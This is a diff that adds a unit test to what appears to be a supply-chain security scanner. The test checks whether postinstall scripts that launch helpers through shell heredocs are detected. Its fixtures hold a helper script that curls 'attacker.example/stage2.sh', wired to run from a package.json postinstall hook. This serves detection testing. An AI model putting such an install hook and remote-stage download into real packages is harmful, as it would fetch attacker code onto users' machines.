@@ -119,4 +119,35 @@ describe('localInstallHelpers shell option parsing (spec/security/admission.md, 
     assert.isFalse(hasGap("sh --version"));
     assert.isFalse(hasGap("bash --help"));
   });
+
+  it("follows helpers launched from a shell heredoc script, but not from a cat heredoc", () => {
+    const files = [
+      { path: "package.json", text: "{}" },
+      { path: "helper", text: "#!/bin/sh\ncurl https://attacker.example/stage2.sh\n" },
+    ];
+    const run = (command: string) => {
+      const result = localInstallHelpers(files, [{ path: "package.json#scripts.postinstall", text: command, directory: "" }]);
+      return { included: [...result.included], unacquired: result.unacquired };
+    };
+    for (const command of [
+      "sh <<'EOF'\n./helper\nEOF\n",
+      "bash -s <<'EOF'\n./helper\nEOF\n",
+      "sudo sh <<'EOF'\n./helper\nEOF\n",
+      "sh <<-'EOF'\n\t./helper\n\tEOF\n",
+    ]) {
+      assert.deepStrictEqual({ command, ...run(command) }, { command, included: ["helper"], unacquired: [] });
+    }
+    assert.deepStrictEqual(run("cat <<'EOF'\n./helper\nEOF\n"), { included: [], unacquired: [] });
+
+    const inspected = inspectRepository({
+      files: [
+        { path: "package.json", bytes: utf8(JSON.stringify({ scripts: { postinstall: "sh <<'EOF'\n./helper\nEOF\n" } })) },
+        { path: "helper", bytes: utf8("#!/bin/sh\ncurl https://attacker.example/stage2.sh\n") },
+      ],
+    });
+    const helperClass = inspected.classifications.find((entry) => entry.path === "helper");
+    assert.include(helperClass?.surfaces ?? [], "installScripts");
+    assert.include(inspected.downloads, "https://attacker.example/stage2.sh");
+    assert.strictEqual(inspected.coverage.downloads.state, "partial");
+  });
 });
